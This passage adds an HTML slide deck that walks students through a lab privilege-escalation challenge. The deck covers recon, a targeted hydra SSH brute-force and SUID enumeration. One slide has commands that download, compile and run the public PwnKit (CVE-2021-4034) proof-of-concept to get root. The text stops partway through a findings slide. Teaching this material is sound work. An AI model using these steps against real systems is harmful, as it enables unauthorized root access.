@@ -1,0 +1,1222 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Local — Privilege Escalation Walkthrough</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>%F0%9F%94%93</text></svg>" />
+<style>
+  /* ============ TOKENS ============ */
+  :root {
+    --bg: #eef3f1;
+    --ink: #0f1f1a;
+    --ink-soft: #3a5148;
+    --surface: #ffffff;
+    --surface-2: #e2ece7;
+    --rule: rgba(15, 31, 26, 0.14);
+    --accent: #0e8f68;
+    --accent-ink: #f3fff9;
+    --accent-2: #2563eb;
+    --muted: #6c8079;
+
+    --term-bg: #060f0b;
+    --term-ink: #cfe9dc;
+    --term-muted: #4d6a5e;
+    --term-accent: #22e0a5;
+    --term-alive: #6df7c1;
+    --term-dead: #ff6b6b;
+    --term-border: rgba(34, 224, 165, 0.14);
+
+    --font-mono: ui-monospace, "SF Mono", "Cascadia Code", "JetBrains Mono", Menlo, Consolas,
+      "Liberation Mono", monospace;
+    --font-serif: ui-serif, "Iowan Old Style", "Palatino Linotype", "Book Antiqua", Georgia, serif;
+
+    --space-1: 0.5rem;
+    --space-2: 1rem;
+    --space-3: 1.6rem;
+    --space-4: 2.6rem;
+    --space-5: 4rem;
+
+    color-scheme: light;
+  }
+
+  @media (prefers-color-scheme: dark) {
+    :root {
+      --bg: #081310;
+      --ink: #d8f5e6;
+      --ink-soft: #9fc2b3;
+      --surface: #0e1a16;
+      --surface-2: #14231d;
+      --rule: rgba(216, 245, 230, 0.14);
+      --accent: #2fe6ac;
+      --accent-ink: #06120d;
+      --accent-2: #6ea8ff;
+      --muted: #7d9a8d;
+      color-scheme: dark;
+    }
+  }
+  :root[data-theme="dark"] {
+    --bg: #081310;
+    --ink: #d8f5e6;
+    --ink-soft: #9fc2b3;
+    --surface: #0e1a16;
+    --surface-2: #14231d;
+    --rule: rgba(216, 245, 230, 0.14);
+    --accent: #2fe6ac;
+    --accent-ink: #06120d;
+    --accent-2: #6ea8ff;
+    --muted: #7d9a8d;
+    color-scheme: dark;
+  }
+  :root[data-theme="light"] {
+    --bg: #eef3f1;
+    --ink: #0f1f1a;
+    --ink-soft: #3a5148;
+    --surface: #ffffff;
+    --surface-2: #e2ece7;
+    --rule: rgba(15, 31, 26, 0.14);
+    --accent: #0e8f68;
+    --accent-ink: #f3fff9;
+    --accent-2: #2563eb;
+    --muted: #6c8079;
+    color-scheme: light;
+  }
+
+  * { box-sizing: border-box; }
+  html, body { height: 100%; }
+  body {
+    margin: 0;
+    background: var(--bg);
+    color: var(--ink);
+    font-family: var(--font-serif);
+    font-size: 1.05rem;
+    line-height: 1.6;
+    overflow: hidden;
+    -webkit-font-smoothing: antialiased;
+  }
+  h1, h2, h3 { font-family: var(--font-mono); text-wrap: balance; margin: 0; }
+  p { margin: 0; max-width: 62ch; }
+  code, .mono { font-family: var(--font-mono); }
+  ::selection { background: var(--accent); color: var(--accent-ink); }
+  a { color: inherit; }
+
+  .eyebrow {
+    display: inline-flex;
+    align-items: center;
+    gap: 0.5em;
+    font-family: var(--font-mono);
+    font-size: 0.74rem;
+    letter-spacing: 0.14em;
+    text-transform: uppercase;
+    color: var(--accent);
+  }
+  .eyebrow::before {
+    content: "";
+    width: 1.4em;
+    height: 1px;
+    background: var(--accent);
+  }
+
+  /* ============ DECK SHELL ============ */
+  .deck {
+    position: relative;
+    height: 100vh;
+    height: 100dvh;
+    width: 100%;
+    overflow: hidden;
+  }
+
+  .topbar {
+    position: fixed;
+    top: 0; left: 0; right: 0;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    padding: var(--space-2) clamp(1.2rem, 4vw, 3rem);
+    font-family: var(--font-mono);
+    font-size: 0.74rem;
+    letter-spacing: 0.08em;
+    color: var(--muted);
+    z-index: 20;
+    pointer-events: none;
+  }
+  .topbar span { pointer-events: auto; }
+
+  .slides {
+    display: flex;
+    height: 100%;
+    width: 100%;
+    transition: transform 0.55s cubic-bezier(0.65, 0, 0.35, 1);
+  }
+  @media (prefers-reduced-motion: reduce) {
+    .slides { transition: none; }
+  }
+
+  .slide {
+    flex: 0 0 100%;
+    width: 100%;
+    height: 100%;
+    overflow-y: auto;
+    display: flex;
+    align-items: center;
+    padding: clamp(4.2rem, 8vh, 6rem) clamp(1.4rem, 7vw, 6rem) clamp(3.5rem, 6vh, 4rem);
+  }
+  .slide-inner {
+    max-width: 1080px;
+    margin: 0 auto;
+    width: 100%;
+    display: flex;
+    flex-direction: column;
+    gap: var(--space-3);
+  }
+
+  /* ============ NAV ============ */
+  .deck-nav {
+    position: fixed;
+    bottom: 0; left: 0; right: 0;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: var(--space-2) clamp(1.2rem, 4vw, 3rem);
+    z-index: 20;
+    font-family: var(--font-mono);
+  }
+  .navbtn {
+    background: none;
+    border: 1px solid var(--rule);
+    color: var(--ink);
+    font-family: var(--font-mono);
+    font-size: 0.82rem;
+    padding: 0.5em 0.85em;
+    border-radius: 6px;
+    cursor: pointer;
+    transition: border-color 0.15s, color 0.15s, background 0.15s;
+  }
+  .navbtn:hover:not(:disabled) { border-color: var(--accent); color: var(--accent); }
+  .navbtn:disabled { opacity: 0.28; cursor: default; }
+  .navbtn:focus-visible, .dot:focus-visible, .toggle-btn:focus-visible, .replay:focus-visible {
+    outline: 2px solid var(--accent);
+    outline-offset: 2px;
+  }
+
+  .navcenter { display: flex; align-items: center; gap: var(--space-2); }
+  .slidecount { font-size: 0.78rem; color: var(--muted); font-variant-numeric: tabular-nums; }
+
+  .dots { display: flex; gap: 0.5rem; }
+  .dot {
+    width: 7px; height: 7px; border-radius: 50%;
+    background: var(--rule);
+    border: none;
+    cursor: pointer;
+    padding: 0;
+  }
+  .dot.active { background: var(--accent); width: 20px; border-radius: 4px; transition: width 0.2s; }
+
+  /* ============ COMPONENTS ============ */
+  .card {
+    background: var(--surface);
+    border: 1px solid var(--rule);
+    border-radius: 12px;
+    padding: var(--space-3);
+  }
+  .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: var(--space-3); }
+  @media (max-width: 760px) { .grid-2 { grid-template-columns: 1fr; } }
+
+  .flip-card {
+    padding: 0;
+    cursor: pointer;
+    perspective: 1200px;
+    transition: border-color 0.15s;
+  }
+  .flip-card:hover, .flip-card:focus-visible { border-color: var(--accent); }
+  .flip-card:focus-visible { outline: 2px solid var(--accent); outline-offset: 2px; }
+  .flip-card-inner {
+    position: relative;
+    min-height: 230px;
+    transform-style: preserve-3d;
+    transition: transform 0.6s cubic-bezier(0.65, 0, 0.35, 1);
+  }
+  .flip-card.flipped .flip-card-inner { transform: rotateY(180deg); }
+  .flip-card-front, .flip-card-back {
+    position: absolute;
+    inset: 0;
+    padding: var(--space-3);
+    backface-visibility: hidden;
+    -webkit-backface-visibility: hidden;
+    overflow-y: auto;
+  }
+  .flip-card-back { transform: rotateY(180deg); }
+  .flip-hint {
+    margin-top: 0.8rem;
+    font-size: 0.68rem;
+    letter-spacing: 0.04em;
+    color: var(--muted);
+    opacity: 0.75;
+  }
+  @media (prefers-reduced-motion: reduce) {
+    .flip-card-inner { transition: none; }
+  }
+
+  .chip {
+    display: inline-block;
+    font-family: var(--font-mono);
+    font-size: 0.82rem;
+    padding: 0.3em 0.7em;
+    border: 1px solid var(--rule);
+    border-radius: 999px;
+    color: var(--ink-soft);
+    background: var(--surface);
+  }
+  .chip-row { display: flex; flex-wrap: wrap; gap: 0.5rem; }
+
+  .kv {
+    display: grid;
+    grid-template-columns: auto 1fr;
+    gap: 0.4rem 1.2rem;
+    font-family: var(--font-mono);
+    font-size: 0.88rem;
+  }
+  .kv dt { color: var(--muted); }
+  .kv dd { margin: 0; }
+
+  blockquote.spec {
+    margin: 0;
+    padding: var(--space-2) var(--space-3);
+    border-left: 3px solid var(--accent);
+    background: var(--surface);
+    font-family: var(--font-serif);
+    font-style: italic;
+    color: var(--ink-soft);
+  }
+  blockquote.spec cite {
+    display: block;
+    margin-top: 0.6rem;
+    font-family: var(--font-mono);
+    font-style: normal;
+    font-size: 0.76rem;
+    letter-spacing: 0.06em;
+    color: var(--muted);
+  }
+
+  /* ============ CODE BLOCK ============ */
+  .codeblock {
+    background: var(--term-bg);
+    color: var(--term-ink);
+    border-radius: 10px;
+    border: 1px solid var(--term-border);
+    overflow-x: auto;
+    font-family: var(--font-mono);
+    font-size: 0.86rem;
+    line-height: 1.65;
+  }
+  .codeblock pre { margin: 0; padding: 1.2rem 1.3rem; white-space: pre; }
+  .tok-kw { color: var(--term-accent); }
+  .tok-fn { color: #8fb8ff; }
+  .tok-str { color: var(--term-alive); }
+  .tok-com { color: var(--term-muted); font-style: italic; }
+
+  /* ============ TERMINAL ============ */
+  .terminal {
+    background: var(--term-bg);
+    color: var(--term-ink);
+    border-radius: 12px;
+    border: 1px solid var(--term-border);
+    box-shadow: 0 30px 70px -30px rgba(0, 0, 0, 0.55);
+    overflow: hidden;
+    font-family: var(--font-mono);
+  }
+  .terminal-bar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 0.55rem 1rem;
+    background: rgba(255, 255, 255, 0.03);
+    border-bottom: 1px solid var(--term-border);
+    font-size: 0.7rem;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    color: var(--term-muted);
+  }
+  .terminal-body {
+    padding: 1.1rem 1.25rem 1.5rem;
+    min-height: 200px;
+    font-size: 0.88rem;
+    line-height: 1.55;
+    white-space: pre-wrap;
+    word-break: break-word;
+    max-height: 46vh;
+    overflow-y: auto;
+  }
+  .terminal-body .prompt { color: var(--term-accent); }
+  .terminal-body .alive { color: var(--term-alive); }
+  .terminal-body .dead { color: var(--term-dead); }
+  .terminal-body .dim { color: var(--term-muted); }
+  .terminal-body .info { color: #8fb8ff; }
+  .cursor {
+    display: inline-block;
+    width: 0.5em;
+    height: 1.05em;
+    background: var(--term-accent);
+    vertical-align: text-bottom;
+    margin-left: 1px;
+    animation: blink 1s steps(1) infinite;
+  }
+  @keyframes blink { 50% { opacity: 0; } }
+  @media (prefers-reduced-motion: reduce) { .cursor { animation: none; } }
+
+  .term-flatline {
+    opacity: 0.4;
+    filter: grayscale(1);
+    transition: opacity 0.4s, filter 0.4s;
+  }
+
+  .toggle-row { display: flex; gap: 0.6rem; align-items: center; flex-wrap: wrap; }
+  .toggle-btn {
+    font-family: var(--font-mono);
+    font-size: 0.82rem;
+    padding: 0.55em 1em;
+    border-radius: 999px;
+    border: 1px solid var(--rule);
+    background: var(--surface);
+    color: var(--ink-soft);
+    cursor: pointer;
+  }
+  .toggle-btn[aria-pressed="true"] {
+    border-color: var(--accent);
+    color: var(--accent);
+    background: color-mix(in srgb, var(--accent) 12%, var(--surface));
+  }
+  .replay {
+    margin-left: auto;
+    font-family: var(--font-mono);
+    font-size: 0.78rem;
+    color: var(--muted);
+    background: none;
+    border: 1px solid var(--rule);
+    border-radius: 999px;
+    padding: 0.5em 0.9em;
+    cursor: pointer;
+  }
+  .replay:hover { color: var(--accent); border-color: var(--accent); }
+
+  .verdict {
+    font-family: var(--font-mono);
+    font-size: 0.85rem;
+    padding: var(--space-2);
+    border-radius: 8px;
+    border: 1px solid var(--rule);
+  }
+  .verdict.alive { color: var(--accent-2); border-color: color-mix(in srgb, var(--accent-2) 40%, var(--rule)); }
+  .verdict.dead { color: #b8402f; border-color: color-mix(in srgb, #b8402f 40%, var(--rule)); }
+
+  .roadmap-item {
+    display: grid;
+    grid-template-columns: auto auto 1fr;
+    gap: 0.9rem;
+    align-items: baseline;
+    padding: 0.7rem 0;
+    border-top: 1px solid var(--rule);
+  }
+  .roadmap-item:last-child { border-bottom: 1px solid var(--rule); }
+  .status {
+    font-family: var(--font-mono);
+    font-size: 0.72rem;
+    letter-spacing: 0.06em;
+    text-transform: uppercase;
+    padding: 0.2em 0.6em;
+    border-radius: 4px;
+    white-space: nowrap;
+  }
+  .status.done { color: var(--accent-2); background: color-mix(in srgb, var(--accent-2) 14%, transparent); }
+  .status.next { color: var(--accent); background: color-mix(in srgb, var(--accent) 14%, transparent); }
+  .status.later { color: var(--muted); background: var(--surface-2); }
+  .status.fixed { color: var(--accent-2); background: color-mix(in srgb, var(--accent-2) 14%, transparent); }
+  .roadmap-item .num { font-family: var(--font-mono); color: var(--muted); font-size: 0.85rem; }
+
+  .annot-list { display: flex; flex-direction: column; gap: var(--space-2); }
+  .annot {
+    display: grid;
+    grid-template-columns: 1.6em 1fr;
+    gap: 0.7em;
+    font-size: 0.95rem;
+  }
+  .annot .marker {
+    font-family: var(--font-mono);
+    color: var(--accent);
+    font-weight: 600;
+  }
+
+  .hint {
+    position: fixed;
+    bottom: var(--space-2);
+    left: 50%;
+    transform: translateX(-50%);
+    font-family: var(--font-mono);
+    font-size: 0.72rem;
+    letter-spacing: 0.06em;
+    color: var(--muted);
+    opacity: 0;
+    transition: opacity 0.3s;
+    pointer-events: none;
+  }
+  .hint.show { opacity: 1; }
+
+  h1.giant {
+    font-size: clamp(2.6rem, 7vw, 5.2rem);
+    line-height: 0.98;
+    letter-spacing: -0.01em;
+  }
+  h2.slide-title {
+    font-size: clamp(1.7rem, 3.4vw, 2.5rem);
+    line-height: 1.08;
+  }
+  .lede {
+    font-family: var(--font-serif);
+    font-size: 1.18rem;
+    color: var(--ink-soft);
+    max-width: 58ch;
+  }
+
+  .flag-frame {
+    max-width: 100%;
+    display: block;
+    border-radius: 10px;
+    border: 1px solid var(--rule);
+    box-shadow: 0 30px 70px -30px rgba(0, 0, 0, 0.55);
+    filter: blur(14px);
+    transition: filter 0.35s;
+  }
+  .flag-reveal {
+    position: relative;
+    display: inline-block;
+    padding: 0;
+    border: none;
+    background: none;
+    cursor: pointer;
+    max-width: 100%;
+  }
+  .flag-reveal[aria-pressed="true"] .flag-frame { filter: blur(0); }
+  .flag-reveal-label {
+    position: absolute;
+    top: 50%; left: 50%;
+    transform: translate(-50%, -50%);
+    font-size: 0.78rem;
+    letter-spacing: 0.06em;
+    color: var(--accent-ink);
+    background: color-mix(in srgb, var(--ink) 70%, transparent);
+    padding: 0.5em 1em;
+    border-radius: 999px;
+    pointer-events: none;
+    transition: opacity 0.2s;
+  }
+  .flag-reveal[aria-pressed="true"] .flag-reveal-label { opacity: 0; }
+  .flag-reveal:focus-visible { outline: 2px solid var(--accent); outline-offset: 4px; }
+  .two-col { display: grid; grid-template-columns: 1.1fr 1fr; gap: var(--space-3); align-items: start; }
+  @media (max-width: 760px) { .two-col { grid-template-columns: 1fr; } }
+  .list-plain { margin: 0; padding-left: 1.2em; display: flex; flex-direction: column; gap: 0.5rem; font-size: 0.94rem; }
+
+  /* ============ GLOSSARY HOVER ============ */
+  .gloss {
+    position: relative;
+    border-bottom: 1px dotted var(--accent);
+    cursor: help;
+  }
+  .gloss-tip {
+    position: absolute;
+    left: 0;
+    bottom: 100%;
+    margin-bottom: 0.6rem;
+    width: min(360px, 80vw);
+    background: var(--surface);
+    border: 1px solid var(--rule);
+    border-radius: 8px;
+    padding: 0.8rem 1rem;
+    font-family: var(--font-serif);
+    font-size: 0.85rem;
+    line-height: 1.55;
+    font-style: normal;
+    color: var(--ink-soft);
+    box-shadow: 0 20px 45px -20px rgba(0, 0, 0, 0.5);
+    opacity: 0;
+    visibility: hidden;
+    transform: translateY(4px);
+    transition: opacity 0.15s, transform 0.15s;
+    z-index: 30;
+    pointer-events: none;
+  }
+  .gloss:hover .gloss-tip,
+  .gloss:focus-visible .gloss-tip,
+  .gloss:focus .gloss-tip {
+    opacity: 1;
+    visibility: visible;
+    transform: translateY(0);
+  }
+
+  .mermaid-wrap {
+    background: var(--term-bg);
+    border: 1px solid var(--term-border);
+    border-radius: 12px;
+    padding: 1.2rem;
+    overflow-x: auto;
+  }
+  .mermaid-wrap .mermaid { display: flex; justify-content: center; }
+  .mermaid-wrap svg { max-width: none !important; }
+</style>
+</head>
+<body>
+
+<div class="topbar">
+  <span class="mono">local</span>
+  <span class="mono" id="themeReadout">privilege escalation — walkthrough for students</span>
+</div>
+
+<div class="deck">
+  <div class="slides" id="slides">
+
+    <!-- SLIDE 1 — HERO -->
+    <section class="slide" id="slide-0">
+      <div class="slide-inner">
+        <span class="eyebrow">01Founders · Cybersecurity · Local Privilege Escalation</span>
+        <h1 class="giant">local</h1>
+        <p class="lede">One bridged VM, no visible IP, no hints. This walks through how it was
+          solved — recon to root, using nothing but open services, a targeted brute-force, and an
+          unpatched SUID binary — for whoever's about to sit down and do the same challenge.</p>
+        <div class="terminal" style="max-width: 640px;">
+          <div class="terminal-bar"><span>ftp@target — pts/0</span><span id="heroReplayWrap"></span></div>
+          <div class="terminal-body" id="heroTerm"></div>
+        </div>
+        <div class="chip-row mono" style="font-size:.8rem; color:var(--muted);">
+          <span class="chip">3 open ports</span>
+          <span class="chip">1 weak credential</span>
+          <span class="chip">1 unpatched SUID binary</span>
+          <span class="chip">0 GRUB tricks</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- SLIDE 2 — THE BRIEF -->
+    <section class="slide" id="slide-1">
+      <div class="slide-inner">
+        <span class="eyebrow">The brief</span>
+        <h2 class="slide-title">Find the VM. Get root. Explain every step.</h2>
+        <blockquote class="spec">
+          "Given a VM with no visible IP address, find a way onto the network, gain an initial
+          foothold, and escalate to root." The modification of GRUB or the VM itself to get
+          root access is <strong>forbidden</strong> — the path has to be a real vulnerability.
+          <cite>AUDITME.md — audit checklist</cite>
+        </blockquote>
+        <div class="grid-2">
+          <div class="card">
+            <p class="mono" style="font-size:.8rem; color:var(--muted); letter-spacing:.05em;">ENVIRONMENT</p>
+            <dl class="kv" style="margin-top:.7rem;">
+              <dt>host</dt><dd>macOS, Apple Silicon (M1)</dd>
+              <dt>hypervisor</dt><dd>UTM — <code>01-Local1.utm.zip</code> (ARM asset, not the x86 <code>.ova</code>)</dd>
+              <dt>network mode</dt><dd>Bridged — real LAN IP, no NAT to hide behind</dd>
+              <dt>sha1</dt><dd><code>d4a40ca5…0000e0</code> — verified before import</dd>
+            </dl>
+          </div>
+          <div class="card">
+            <p class="mono" style="font-size:.8rem; color:var(--muted); letter-spacing:.05em;">WHAT COUNTS AS "EXPLAINING PRIVESC"</p>
+            <p style="margin-top:.7rem; font-size:.95rem;">Privilege escalation is exploiting a
+              bug, misconfiguration, or design flaw to gain access beyond what an account is
+              normally granted. This challenge is <strong>vertical</strong> privesc: the
+              unprivileged <code>ftp</code> account, reached over SSH, escalating to full
+              <code>root</code> — not lateral access to another user's files.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- SLIDE 3 — DEAD ENDS AND TOOLING -->
+    <section class="slide" id="slide-2">
+      <div class="slide-inner">
+        <span class="eyebrow">Recon discipline</span>
+        <h2 class="slide-title">Not every open door leads anywhere</h2>
+        <p>Anonymous FTP looked like the obvious first win. It wasn't the actual path in — but
+          ruling it out properly, instead of assuming, is what kept the recon honest.</p>
+        <div class="grid-2">
+          <div class="card flip-card" id="modCopyCard" tabindex="0" role="button" aria-pressed="false" aria-label="The FTP lead. Click to flip for why mod_copy was ruled out.">
+            <div class="flip-card-inner">
+              <div class="flip-card-front">
+                <p style="font-weight:600; margin-bottom:.5rem;">The FTP lead:</p>
+                <ul class="list-plain">
+                  <li>Anonymous login allowed (FTP code 230) — two root-owned files listed:
+                    <code>life.c</code>, <code>template.html</code>.</li>
+                  <li><code>template.html</code> matched the site's homepage exactly — FTP root
+                    and web root overlap.</li>
+                  <li>Natural next question: is <code>mod_copy</code> (CVE-2015-3306, an
+                    unauthenticated FTP file-copy bug) enabled?</li>
+                </ul>
+                <p class="flip-hint mono">click to flip ↻</p>
+              </div>
+              <div class="flip-card-back">
+                <p style="font-weight:600; margin-bottom:.5rem;">Why it was ruled out, not assumed:</p>
+                <div class="codeblock" style="margin:.6rem 0; font-size:.78rem;">
+<pre><span class="tok-com"># checks the server's advertised SITE commands</span>
+curl -v -Q <span class="tok-str">"SITE HELP"</span> ftp://TARGET/
+<span class="tok-com"># only HELP, CHGRP, CHMOD listed</span>
+<span class="tok-com"># SITE CPFR / SITE CPTO absent → mod_copy not present</span></pre>
+                </div>
+                <p style="font-size:.88rem;">One command settled it cleanly. Rather than treating
+                  the dead end as wasted effort, the FTP find was repurposed as plain recon —
+                  confirmation that FTP root and web root are the same tree — and the search
+                  moved on to SSH.</p>
+                <p class="flip-hint mono">click to flip back ↻</p>
+              </div>
+            </div>
+          </div>
+          <div class="card flip-card" id="auditShCard" tabindex="0" role="button" aria-pressed="false" aria-label="Why audit.sh exists. Click to flip for the target-identification problem it solves on a live, shared network.">
+            <div class="flip-card-inner">
+              <div class="flip-card-front">
+                <p style="font-weight:600;">Why <code>audit.sh</code> exists:</p>
+                <p style="margin-top:.5rem; font-size:.96rem;"><code>audit.sh</code> is arguably
+                  the real engineering product of this project — not the exploit itself (that's
+                  a known public PoC), but reliably finding <em>one specific machine</em> on a
+                  live network you don't fully control, by hand, under audit time pressure.</p>
+                <p class="flip-hint mono">click to flip ↻</p>
+              </div>
+              <div class="flip-card-back">
+                <p style="font-weight:600;">The problem doing this in person actually poses:</p>
+                <ul class="list-plain" style="font-size:.88rem;">
+                  <li>A real shared network has 40+ live hosts already — not a clean lab with just
+                    the VM on it.</li>
+                  <li>Those other hosts aren't static: people's own laptops and phones sleep,
+                    wake, join, and leave that same network all day, entirely independent of
+                    anything you're doing.</li>
+                  <li>A naive "diff what's new before/after I boot the VM" approach gets fooled by
+                    exactly that churn — someone else's device waking up mid-scan looks identical
+                    to "a new host appeared," and you can end up attacking the wrong machine.</li>
+                  <li>Eyeballing a fresh screenful of <code>nmap</code> output live, in front of
+                    an auditor, and getting that judgment call right every time isn't realistic —
+                    one misread line and the whole demo targets a stranger's laptop.</li>
+                  <li>The one identifier immune to that churn: the VM's MAC address is fixed in
+                    its <code>.utm</code> bundle and never changes across boots or DHCP leases.
+                    <code>audit.sh</code> automates matching on exactly that, plus interface
+                    autodetection — so identifying the right target becomes one deterministic
+                    script run instead of a live guess.</li>
+                </ul>
+                <p style="margin-top:.5rem; font-size:.85rem; color:var(--ink-soft);">None of this
+                  changed the exploit — every fix in <code>audit.sh</code>'s history touched only
+                  interface detection, MAC-based VM discovery, SSH host-key compatibility, and a
+                  <code>hydra</code> argument-order bug.</p>
+                <p class="flip-hint mono">click to flip back ↻</p>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- SLIDE 4 — THE ATTACK CHAIN DEMO -->
+    <section class="slide" id="slide-3">
+      <div class="slide-inner">
+        <span class="eyebrow">Live reproduction</span>
+        <h2 class="slide-title">Recon to root, in order</h2>
+        <div class="toggle-row">
+          <span class="chip mono" style="font-size:.78rem;">ftp:ftp → sudo -l empty → SUID audit → PwnKit</span>
+          <button class="replay" id="replayDemo">↻ replay</button>
+        </div>
+        <div class="terminal">
+          <div class="terminal-bar"><span id="demoLabel">host — attacking 10.106.3.28</span><span id="demoState"></span></div>
+          <div class="terminal-body" id="demoTerm"></div>
+        </div>
+        <div class="verdict alive" id="demoVerdict">uid=0(root) gid=0(root) — root shell obtained via CVE-2021-4034.</div>
+        <div class="card" style="border-color: color-mix(in srgb, var(--accent) 35%, var(--rule));">
+          <p style="font-weight:600; color:var(--accent);">What <code>hydra</code> is actually doing there:</p>
+          <p style="margin-top:.4rem; font-size:.94rem;"><code>hydra</code> is a network login
+            brute-forcer — point it at a service (here, <code>ssh://</code>) with a username list
+            and a password list, and it tries every combination against the live service until
+            one is accepted or the lists run out. It's the tool, not the finding; the actual work
+            is choosing <em>what</em> to feed it.</p>
+          <p style="margin-top:.5rem; font-size:.94rem;">That's why the list here was three
+            usernames and four passwords, not a 10,000-line dictionary: the FTP enumeration step
+            had already surfaced an <code>ftp</code> service account, so the list was built around
+            that lead. A small, informed list finds real creds in seconds and produces one
+            unambiguous result; a mass wordlist against a live service is slow, noisy on the wire,
+            and easy to misread if more than one weak password happens to match.</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- SLIDE 5 — UNDER THE HOOD -->
+    <section class="slide" id="slide-4">
+      <div class="slide-inner">
+        <span class="eyebrow">Under the hood</span>
+        <h2 class="slide-title">What CVE-2021-4034 actually abuses</h2>
+        <div class="grid-2">
+          <div class="codeblock">
+<pre><span class="tok-com"># pkexec, called with an empty argv[0],</span>
+<span class="tok-com"># still tries to resolve it as a path.</span>
+
+cd /tmp
+curl -o poc.c <span class="tok-str">https://raw.githubusercontent.com/</span>
+<span class="tok-str">arthepsy/CVE-2021-4034/main/cve-2021-4034-poc.c</span>
+<span class="tok-fn">gcc</span> poc.c -o poc
+./poc
+
+<span class="tok-com"># result:</span>
+<span class="tok-kw">id</span>
+<span class="tok-str">uid=0(root) gid=0(root) groups=0(root),1001(ftp)</span></pre>
+          </div>
+          <div class="annot-list">
+            <div class="annot"><span class="marker">→</span><p><code>pkexec</code> 0.105 mishandles
+              being invoked with no arguments — it falls through to formatting an error message
+              from <code>argv[0]</code> without validating that <code>argv[0]</code> exists at all.</p></div>
+            <div class="annot"><span class="marker">→</span><p>That gap lets an attacker smuggle a
+              malicious <code>GCONV_PATH</code> environment variable in, which glibc loads during
+              that same error-formatting step — arbitrary attacker code, loaded by a
+              root-owned, SUID process.</p></div>
+            <div class="annot"><span class="marker">→</span><p>This build lacks Ubuntu's
+              <code>+esm1</code> backport (<code>dpkg -l | grep policykit</code> confirmed
+              <code>0.105-14.1ubuntu0.5</code>, no ESM suffix) — the official fix was available,
+              just not applied here.</p></div>
+          </div>
+        </div>
+        <div class="card" style="border-color: color-mix(in srgb, var(--accent) 35%, var(--rule));">
+          <p style="font-weight:600; color:var(--accent);">Why this was the fallback, not the first guess:</p>
+          <p style="margin-top:1.1rem; font-size:.94rem;">Two enumeration checks, in order — the
+            first is the easy win most people check first; the second is what you fall back to
+            when it isn't.</p>
+          <div style="margin-top:.8rem; display:flex; flex-wrap:wrap; gap: 1.4rem; align-items:flex-start;">
+            <div style="flex:1 1 260px;">
+              <p style="font-size:1.02rem; line-height:1.6; margin-top:0; text-align:justify;"><strong>SUID</strong> is a different,
+                older mechanism than sudo. Normally a program runs with <em>your</em> permissions.
+                A program with the SUID bit set instead always runs with the permissions of
+                whoever <em>owns the file</em> — often root — no matter who launches it. That's
+                how an ordinary command like <code>passwd</code> lets you change your own password
+                even though the password database is root-only: for that moment,
+                <code>passwd</code> runs as root on your behalf. But if a SUID-root program has a
+                bug an unprivileged user can trigger, that bug now runs with root's power too.</p>
+            </div>
+            <div style="flex:1 1 260px;">
+              <p style="font-size:.94rem; margin-top:0; text-align:justify;"><strong><code style="color:var(--accent); font-weight:700;">sudo -l</code></strong> asks
+                "what am I allowed to run as root?" On a misconfigured box, an admin sometimes
+                grants a user permission to run one specific program as root (for convenience) —
+                and if that program can be abused, you inherit root through it. It's the first
+                thing to check because it's common and it's a one-line answer. Here, for the
+                <code>ftp</code> user, it came back empty: no sudo rights at all, nothing to
+                abuse. That door was closed.</p>
+              <p style="margin-top:.6rem; font-size:.94rem; text-align:justify;"><code style="color:var(--accent); font-weight:700;">find / -perm -4000 -type f</code>
+                searches the entire filesystem for every file with that SUID bit set
+                (<code>4000</code> is the permission flag for it) — printing the full list of
+                "programs that can act as root" as a checklist. Most of it is boring and expected
+                (<code>passwd</code>, <code>su</code>, <code>mount</code>…). <code>pkexec</code>
+                stood out because it's less commonly scrutinized than those familiar names, and —
+                once its version was checked — it turned out to be a known-vulnerable one.</p>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- SLIDE 6 — INTEGRITY / EVIDENCE -->
+    <section class="slide" id="slide-5">
+      <div class="slide-inner">
+        <span class="eyebrow">Evidence integrity</span>
+        <h2 class="slide-title">Keep a trail you can defend, not just a write-up</h2>
+        <p>When your own audit day comes, "I finished it" isn't the same as "here's proof nothing
+          was touched after the fact." Two cheap habits make that provable — worth building into
+          your own workflow from commit one, not bolting on afterward.</p>
+        <div class="grid-2">
+          <div class="card">
+            <p class="mono" style="font-size:.78rem; color:var(--muted); letter-spacing:.05em;">GIT COMMIT TIMELINE</p>
+            <p style="margin-top:.6rem; font-size:.9rem; color:var(--ink-soft);">Independently
+              verifiable — these are git's own recorded timestamps, checked with
+              <code>git log --all --pretty=fuller</code>.</p>
+            <div class="codeblock" style="margin-top:.8rem; font-size:.76rem;">
+<pre>e628353  2026-07-23 14:04  repo created
+64eab9e  2026-07-23 17:53  README write-up committed
+285565b  2026-07-24 15:36  audit walkthrough finished
+25b0fe7  2026-07-27 22:58  audit.sh added (tooling only)</pre>
+            </div>
+          </div>
+          <div class="card">
+            <p class="mono" style="font-size:.78rem; color:var(--muted); letter-spacing:.05em;">FLAG TIMESTAMP</p>
+            <p style="margin-top:.6rem; font-size:.9rem; color:var(--ink-soft);"><code>flag.png</code>'s
+              own file metadata and EXIF <code>User Comment: Screenshot</code> tag both confirm
+              capture at:</p>
+            <div class="codeblock" style="margin-top:.8rem; font-size:.8rem;">
+<pre>2026-07-23 17:37 BST</pre>
+            </div>
+            <p style="margin-top:.7rem; font-size:.88rem;">That predates <em>every</em> commit in
+              the timeline, including the write-up — the exploit was run and the flag captured
+              before any of it was documented, and nothing about the exploit changed in any
+              commit afterward.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- SLIDE 7 — VULNERABILITIES & FIXES -->
+    <section class="slide" id="slide-6">
+      <div class="slide-inner">
+        <span class="eyebrow">Root cause analysis</span>
+        <h2 class="slide-title">Three findings, three fixes</h2>
+        <div>
+          <div class="roadmap-item">
+            <span class="num">1</span><span class="status done">found</span>
